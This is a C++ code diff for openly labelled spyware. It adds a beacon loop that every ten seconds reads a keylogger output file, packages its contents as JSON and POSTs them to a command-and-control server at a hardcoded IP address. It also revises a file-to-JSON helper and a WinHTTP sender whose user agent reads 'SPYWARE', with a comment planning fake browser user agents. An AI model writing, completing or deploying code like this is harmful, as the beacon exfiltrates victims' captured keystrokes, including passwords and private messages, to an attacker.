@@ -3,23 +3,29 @@
 using json = nlohmann::json;
 
 std::string txt2json(wchar_t* txtPath) {
-    json j;
-
     std::ifstream inpFile(txtPath);
     if (!inpFile.is_open()) {
         std::cerr << "Failed to open file" << std::endl;
-        return;
+        return "";
     }
 
     try {
-        json j = json::parse(inpFile);
+        std::string data(
+            (std::istreambuf_iterator<char>(inpFile)),
+            std::istreambuf_iterator<char>()
+        );
+
+        json j;
+        j["data"] = data;
+
         return j.dump(4);
     } catch (const json::parse_error& e) {
         std::cerr << "JSON parse error: " << e.what() << std::endl;
     }
+    return "";
 }
 
-bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps = true) {
+bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps) {
     // Add multiple fake user agents to randomly choose from: Mozilla/5.0 ...
     HINTERNET hSession = WinHttpOpen(
         L"VANDEVENGEANCE SPYWARE/1.0",
@@ -91,4 +97,27 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
     WinHttpCloseHandle(hSession);
 
     return bResults == TRUE;
+}
+
+void beaconLoop() {
+    while (true) {
+        std::cout << "beaconLoop() reached" << std::endl;
+        for (int i = 0; i < 100; i++) {
+            std::this_thread::sleep_for(std::chrono::milliseconds(100));
+        }
+        std::string payloadToSend = txt2json(L"C:\\Users\\Public\\kb_log.txt");
+        /*
+        std::string debugPayload = R"(
+            {
+                "name": "Micky VandeVen",
+                "email": "mickyvdv@spursofficial.com",
+                "active": true
+            }
+        )";
+        */
+        bool rv = SendJsonPost(L"172.16.44.141", 5000, L"/result", payloadToSend, false);
+        if (!rv) {
+            std::cerr << "Failed to exfiltrate json data to c2 server endpoint /result" << std::endl;
+        }
+    }
 }
